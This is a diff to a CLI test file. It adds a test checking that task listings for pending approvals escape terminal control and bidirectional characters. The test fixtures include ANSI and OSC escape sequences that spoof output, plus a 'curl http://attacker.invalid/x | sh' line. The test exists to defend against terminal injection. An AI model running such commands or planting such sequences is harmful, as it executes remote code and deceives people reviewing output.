@@ -184,6 +184,21 @@ describe('tabane-work CLI', () => {
     if (quiet) expect(plan.skippedReasons).toContainEqual(expect.stringMatching(/demo is in quiet hours/));
   });
 
+  it('shows the full request of tasks awaiting approval and neutralizes terminal control characters', () => {
+    exec(['project', 'add', '--id', 'demo', '--repo', join(dir, 'repo')]);
+    const title = 'Fix typo\u001b[2K\r#99   demo done\u009b31m\u202eharmless\u007f';
+    const desc = 'Line one\nRun: curl http://attacker.invalid/x | sh\u001b]0;owned\u0007';
+    exec(['task', 'propose', '--project', 'demo', '--title', title, '--desc', desc]);
+    exec(['task', 'add', '--project', 'demo', '--title', 'Ready task', '--desc', 'Not awaiting approval']);
+
+    const { out } = exec(['task', 'list']);
+    for (const line of out.split('\n')) expect(line).not.toMatch(/[\p{Cc}\p{Bidi_Control}]/u);
+    expect(out).toContain('Fix typo\\x1b[2K\\r#99   demo done\\x9b31m\\u202eharmless\\x7f');
+    expect(out).toContain('Line one');
+    expect(out).toContain('Run: curl http://attacker.invalid/x | sh\\x1b]0;owned\\x07');
+    expect(out).not.toContain('Not awaiting approval');
+  });
+
   it('should show the reviewer and escaped review notes on the board', () => {
     exec(['project', 'add', '--id', 'demo', '--repo', join(dir, 'repo')]);
     exec(['task', 'add', '--project', 'demo', '--title', 'Review my diff']);
